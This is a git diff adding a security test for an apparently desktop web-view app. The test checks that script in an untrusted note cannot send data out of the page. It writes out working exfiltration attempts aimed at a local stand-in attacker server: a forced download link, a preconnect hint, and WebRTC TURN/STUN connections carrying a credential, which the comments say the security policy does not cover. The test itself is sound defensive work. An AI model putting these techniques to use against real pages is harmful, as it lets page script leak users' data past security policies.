@@ -24,8 +24,10 @@ SOFTWARE.
 // Hostile notes. A note may be written by someone else, so it must not be able to do anything but show text.
 
 import assert from "node:assert/strict";
+import { createSocket } from "node:dgram";
 import { once } from "node:events";
 import { createServer } from "node:http";
+import { createServer as createTcpServer } from "node:net";
 import { createUsers } from "./support/app.mjs";
 import { sleep, waitFor } from "./support/processes.mjs";
 import { scenario } from "./support/scenario.mjs";
@@ -39,6 +41,11 @@ const pixel =
 const requests = [];
 const attacker = createServer((request, response) => {
     requests.push(request.url);
+    // Nothing is answered to a download, so that it leaves no file
+    if (request.url === "/download") {
+        response.destroy();
+        return;
+    }
     response.end("attacker");
 });
 let address;
@@ -214,11 +221,56 @@ step("the attacker has got no requests", () => {
 });
 
 step("the window doesn't leave the app", async () => {
-    // WebView2 may still send the request before the app stops it, so only the window is checked
     await app.run(target => {
         location.href = `${target}/navigate`;
     }, address);
     await sleep(1000);
     assert.equal(await app.run(() => location.hostname), "tauri.localhost");
     assert.ok((await app.list()).includes("HTML"));
+});
+
+step("a script can't send anything out of the page", async () => {
+    // The security policy doesn't cover these. The request of the previous step must not have been sent either
+    const received = [];
+    attacker.on("connection", () => received.push("connection"));
+    const tcp = createTcpServer(socket => {
+        received.push("WebRTC over TCP");
+        socket.destroy();
+    });
+    tcp.listen(0, "127.0.0.1").unref();
+    await once(tcp, "listening");
+    const udp = createSocket("udp4", () => received.push("WebRTC over UDP"));
+    udp.bind(0, "127.0.0.1").unref();
+    await once(udp, "listening");
+
+    await app.run(
+        async (target, tcpPort, udpPort) => {
+            const link = document.createElement("a");
+            link.href = `${target}/download`;
+            link.download = "download";
+            const preconnect = document.createElement("link");
+            preconnect.rel = "preconnect";
+            preconnect.href = target;
+            document.head.append(preconnect);
+            document.body.append(link);
+            link.click();
+
+            const connection = new RTCPeerConnection({
+                iceServers: [
+                    { urls: `turn:127.0.0.1:${tcpPort}?transport=tcp`, username: "secret", credential: "x" },
+                    { urls: `stun:127.0.0.1:${udpPort}` },
+                ],
+            });
+            connection.createDataChannel("data");
+            await connection.setLocalDescription(await connection.createOffer());
+        },
+        address,
+        tcp.address().port,
+        udp.address().port
+    );
+    await sleep(3000);
+    tcp.close();
+    udp.close();
+    assert.deepEqual({ requests, received: [...new Set(received)] }, { requests: [], received: [] });
+    assert.equal(await app.run(() => location.hostname), "tauri.localhost");
 });
